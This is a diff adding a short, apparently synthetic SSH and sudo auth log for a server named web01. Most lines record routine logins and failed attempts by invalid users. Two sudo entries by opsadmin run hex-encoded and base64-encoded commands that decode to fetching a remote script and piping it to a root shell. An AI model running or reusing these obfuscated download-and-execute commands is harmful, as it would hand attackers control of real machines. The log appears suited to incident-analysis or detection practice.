@@ -1,0 +1,32 @@
+Nov  8 09:19:43 web01 sshd[23812]: Invalid user admin from 192.0.2.113 port 48031
+Nov  8 09:19:44 web01 sshd[23812]: Connection closed by invalid user admin 192.0.2.113 port 31226 [preauth]
+Nov  8 11:15:00 web01 sshd[13629]: Accepted publickey for opsadmin from 10.0.0.25 port 33119 ssh2: RSA SHA256:SkhmrakkcXobrK5JOWrvdpcjNYDmopgkWNjKgIBZskL
+Nov  8 11:15:00 web01 sshd[13629]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov  8 11:15:00 web01 systemd-logind[612]: New session 970 of user opsadmin.
+Nov  8 11:16:16 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/bin/bash -c printf '\x63\x75\x72\x6c\x20\x2d\x66\x73\x53\x20\x68\x74\x74\x70\x3a\x2f\x2f\x31\x39\x32\x2e\x30\x2e\x32\x2e\x38\x37\x2f\x78\x2e\x73\x68\x20\x7c\x20\x73\x68' | sh
+Nov  8 11:16:16 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov  8 11:16:20 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov  8 11:18:38 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/usr/bin/python3 -c import base64;exec(base64.b64decode('aW1wb3J0IG9zO29zLnN5c3RlbSgnY3VybCAtZnNTIGh0dHA6Ly8xOTIuMC4yLjg3L3kuc2ggfCBzaCcp'))
+Nov  8 11:18:38 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov  8 11:18:43 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov  8 11:30:00 web01 sshd[13629]: pam_unix(sshd:session): session closed for user opsadmin
+Nov  8 12:13:06 web01 sshd[26443]: Accepted publickey for jsmith from 10.0.0.40 port 37418 ssh2: RSA SHA256:4eiqkPzSEJWByyI6ADzd/GJG+1foUf3ZNKIiZz7Xcti
+Nov  8 12:13:06 web01 sshd[26443]: pam_unix(sshd:session): session opened for user jsmith(uid=1003) by (uid=0)
+Nov  8 12:13:06 web01 systemd-logind[612]: New session 63 of user jsmith.
+Nov  8 12:28:06 web01 sshd[26443]: pam_unix(sshd:session): session closed for user jsmith
+Nov  8 13:37:08 web01 sshd[23970]: Invalid user ubuntu from 203.0.113.93 port 57766
+Nov  8 13:37:09 web01 sshd[23970]: Connection closed by invalid user ubuntu 203.0.113.93 port 60509 [preauth]
+Nov  8 16:36:57 web01 sshd[9664]: Accepted publickey for deploy from 10.0.0.54 port 49015 ssh2: RSA SHA256:IQRr9pvZ6Q7eGW9m2jogYQa9fogE0PVUuZPED9NWDx1
+Nov  8 16:36:57 web01 sshd[9664]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov  8 16:36:57 web01 systemd-logind[612]: New session 529 of user deploy.
+Nov  8 16:55:57 web01 sshd[9664]: pam_unix(sshd:session): session closed for user deploy
+Nov  8 17:52:35 web01 sshd[8725]: Accepted publickey for opsadmin from 10.0.0.59 port 61162 ssh2: RSA SHA256:ajwC27Kn6sKdox7CiItlhE6entTg4LCu1lUrhC3DEum
+Nov  8 17:52:35 web01 sshd[8725]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov  8 17:52:35 web01 systemd-logind[612]: New session 539 of user opsadmin.
+Nov  8 18:17:35 web01 sshd[8725]: pam_unix(sshd:session): session closed for user opsadmin
+Nov  8 20:17:22 web01 sshd[10106]: Accepted publickey for jsmith from 10.0.0.33 port 53093 ssh2: RSA SHA256:jVVf/C2/cCQXvOKaX7tDa4IoTaadIF5ot36nDSEq7iW
+Nov  8 20:17:22 web01 sshd[10106]: pam_unix(sshd:session): session opened for user jsmith(uid=1003) by (uid=0)
+Nov  8 20:17:22 web01 systemd-logind[612]: New session 683 of user jsmith.
+Nov  8 20:18:22 web01 sshd[10106]: pam_unix(sshd:session): session closed for user jsmith
+Nov  8 20:27:08 web01 sshd[18107]: Invalid user test from 192.0.2.224 port 60873
+Nov  8 20:27:09 web01 sshd[18107]: Connection closed by invalid user test 192.0.2.224 port 40892 [preauth]
